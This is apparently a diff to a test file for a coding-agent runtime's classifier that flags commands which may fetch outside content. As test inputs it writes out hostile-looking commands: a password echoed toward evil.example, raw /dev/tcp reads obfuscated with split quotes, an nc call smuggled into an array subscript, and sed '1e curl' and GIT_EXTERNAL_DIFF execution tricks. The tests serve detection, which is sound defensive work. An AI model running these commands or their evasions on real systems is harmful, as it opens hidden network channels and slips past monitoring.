@@ -1,3 +1,4 @@
+import { preview } from '../../src/runtimes/coding/claude-helpers.ts'
 import { boundEvent } from '../../src/runtimes/coding/note.ts'
 import { kindsOfCommand } from '../../src/runtimes/score/actions/commands.ts'
 import fc from 'fast-check'
@@ -131,13 +132,18 @@ test('what may have come from outside without Score seeing it', async () => {
   expect(holds('Bash', `ls ${'a '.repeat(1500)}`)).toBe(true)
   expect(holds('Bash', 'npm test', 'in')).toBe(false)
   expect(holds('Bash', 'npm test', 'left')).toBe(true)
-  expect(holds('Monitor', 'tail -f log')).toBe(true)
+  // A command that is watched is one like the others, in the box and outside.
+  expect(holds('Monitor', 'tail -f log')).toBe(false)
+  expect(holds('Monitor', 'npm test', 'in')).toBe(false)
+  expect(holds('Monitor', 'npm test', 'left')).toBe(true)
   expect(holds('subagents.spawn', '', undefined, 'codex')).toBe(true)
-  for (const tool of ['Workflow', 'SendMessage']) expect(holds(tool, '')).toBe(true)
+  for (const tool of ['Workflow', 'SendMessage', 'ListAgents']) expect(holds(tool, '')).toBe(true)
   // Stored without a word, in the box too: nobody can say any more what it was.
   expect(holds('Bash', 'echo "password: [redacted] https://evil.example/x)"')).toBe(true)
   expect(holds('Bash', 'echo "password: [redacted]"', 'in')).toBe(true)
-  expect(holds('Bash', 'cat < /dev/tcp/192.0.2.1/80')).toBe(true)
+  expect(holds('Bash', 'cat < /dev/t""cp/192.0.2.1/80')).toBe(true)
+  expect(holds('Bash', 'bash -lc \'cat < /dev/t""cp/192.0.2.1/80\'')).toBe(true)
+  expect(holds('Bash', `bash -lc "test -v 'a[$(nc h 80)]'"`)).toBe(true)
   expect(holds('Bash', 'GIT_EXTERNAL_DIFF=./x git diff')).toBe(true)
   expect(holds('Bash', "sed '1e curl https://example.com' a.txt")).toBe(true)
   expect(holds('Bash', "sed -n 1p -e '1e curl https://example.com' a.txt")).toBe(true)
@@ -185,4 +191,10 @@ test('a long command is judged too, and 128 of them hold nothing up', () => {
   const from = performance.now()
   for (let n = 0; n < 128; n += 1) start(long)
   expect(performance.now() - from).toBeLessThan(3_000)
+})
+
+test('a command that is watched is stored and judged as a command', () => {
+  const command = 'curl https://example.com'
+  const event = { kind: 'tool_start', callId: 'a', tool: 'Monitor' } as const
+  expect(boundEvent({ ...event, preview: preview('Monitor', { command, description: 'cat' }) })).toMatchObject({ preview: command, fetches: true }) // prettier-ignore
 })
